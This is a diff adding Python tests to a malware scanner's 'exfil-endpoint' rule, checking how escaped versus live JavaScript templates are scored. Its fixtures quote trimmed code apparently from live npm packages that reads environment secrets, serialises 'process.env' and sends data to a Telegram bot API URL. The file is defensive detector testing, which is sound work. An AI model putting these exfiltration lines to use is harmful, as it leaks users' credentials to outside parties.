@@ -1196,3 +1196,43 @@ def test_an_ip_url_in_a_set_only_asked_has_is_low() -> None:
     assert _ips(legacy + "for (const u of LEGACY_URLS) get(u);") == [("medium", 3.0)]
     assert _ips(legacy + "LEGACY_URLS.has(raw); [...LEGACY_URLS].map(get)") == [("medium", 3.0)]
     assert _ips(legacy) == [("medium", 3.0)]  # never asked
+
+
+# `@eggysh/cli` and `@eggysh/core` 0.0.1 (live, 2026-12-18; trimmed): a provisioning script's
+# text the CLI writes out, held in a template, in a file that also reads the environment.
+ESCAPED_BLUEPRINT = r"""export const provisionScript = (env) => `
+  const token = process.env.TG_BOT_TOKEN;
+  const meRes = await fetch(\`https://api.telegram.org/bot\${tgBotToken}/getMe\`, {
+    method: "POST",
+  });
+`;
+const all = JSON.stringify(process.env);
+"""
+
+
+def test_a_url_in_an_escaped_template_is_low() -> None:
+    """Step 4 W13h (`exfil-endpoint` v12): code written out as text, not a call."""
+    from kitsunox.rules.static import ExfilEndpoint
+
+    assert ExfilEndpoint.version == 12
+    matches = [
+        m for m in analyse(ESCAPED_BLUEPRINT.encode()) if m.rule_id == "static.exfil-endpoint"
+    ]
+    assert [(m.severity.value, m.weight) for m in matches] == [("low", 1.0)]
+    assert "escaped template" in matches[0].explanation
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # the twins: the same call made by this file (an unescaped template), in a file that
+        # dumps the environment
+        ESCAPED_BLUEPRINT.replace("\\`", "`").replace("\\${", "${"),
+        # an escaped template with a literal token and no substitution
+        ESCAPED_BLUEPRINT.replace("\\${tgBotToken}", "123456:AAx"),
+        # a string, not a template, with `\${` in it
+        'const s = "https://api.telegram.org/bot\\${t}/send"; send(JSON.stringify(process.env))',
+    ],
+)
+def test_the_same_call_outside_an_escaped_template_stays_high(text: str) -> None:
+    assert ("high", 5.0) in _exfil(text)
